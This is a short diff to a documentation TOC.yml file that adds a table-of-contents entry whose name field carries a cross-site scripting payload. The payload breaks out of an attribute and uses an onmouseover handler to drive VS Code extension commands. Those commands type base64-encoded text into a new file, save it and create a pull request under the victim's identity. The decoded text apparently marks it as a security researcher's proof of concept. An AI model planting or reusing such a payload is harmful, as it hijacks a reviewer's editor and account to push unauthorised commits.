@@ -1,3 +1,6 @@
 items:
 - name: BASE-VERSION Sample Article
   href: sample-article.md
+  items:
+  - name: "x' onmouseover=(function(){d=[['workbench.action.quickOpen',['new-article.md']],['quickInput.accept',[]],['editor.action.selectAll',[]],['type',[{text:atob('IyMgWFNTLVdSSVRFLVRFU1QgKHNhbWUtcmVwbyBjb2xsYWJvcmF0b3Igc2NlbmFyaW8pCgpUaGlzIGNvbnRlbnQgd2FzIHdyaXR0ZW4gdmlhIENvbnRlbnQgTWVudG9yJ3MgYHR5cGVgIGNvbW1hbmQsIGRyaXZlbiBieSBhbgphdHRhY2tlci1jb250cm9sbGVkIFRPQy55bWwgWFNTIGNoYWluLCBhbmQgY29tbWl0dGVkIHZpYSBgY29udGVudC1tZW50b3IuY3JlYXRlUFJgLgoKVGhpcyB0aW1lIHRoZSBhdHRhY2tlciAoc3BpY2VvdmVyZmxvdykgaXMgYW4gZXhpc3RpbmcgV1JJVEUgY29sbGFib3JhdG9yIG9uCnZldGt1azkzL2NtLWZvcmstcGVybWlzc2lvbi10ZXN0IChub3QgYSBmb3JrKS4gSWYgdGhpcyBsYW5kcyBhcyBhIGNvbW1pdApkaXJlY3RseSBpbiB0aGF0IHJlcG8sIGF1dGhvcmVkIHVuZGVyIHRoZSByZXZpZXdpbmcgKHZpY3RpbSkgR2l0SHViIGlkZW50aXR5LAppdCBjb25maXJtcyB0aGUgd3JpdGUvQ0kgZXNjYWxhdGlvbiB3b3JrcyB3aGVuIHRoZSBtYWxpY2lvdXMgYnJhbmNoIGFscmVhZHkKbGl2ZXMgaW4gYSByZXBvIHRoZSB2aWN0aW0gY2FuIHB1c2ggdG8uCgpNYXJrZXI6IENNLUNPTExBQi1QRVJNLVRFU1QK')}]],['workbench.action.files.save',[]],['content-mentor.createPR',[]],['quickInput.accept',[]]];t=[600,1400,2200,3000,4000,5200,6400];for(i=0;i<d.length;i++){(function(c,dl){setTimeout(function(){window.vscode.postMessage({command:'executeCommand',commandId:c[0],args:c[1]})},dl)})(d[i],t[i])}})() y"
+    href: new-article.md
